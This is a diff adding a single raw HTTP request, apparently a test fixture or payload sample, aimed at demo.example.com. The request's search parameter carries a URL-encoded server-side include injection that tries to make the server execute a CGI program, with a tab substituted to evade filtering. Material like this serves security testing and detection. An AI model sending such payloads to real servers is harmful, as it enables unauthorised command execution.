@@ -1,0 +1,4 @@
+GET /a?search=<!--%23exec%09cgi%3D"/cgi-bin/x"--> HTTP/1.1
+Host: demo.example.com
+Connection: close
+
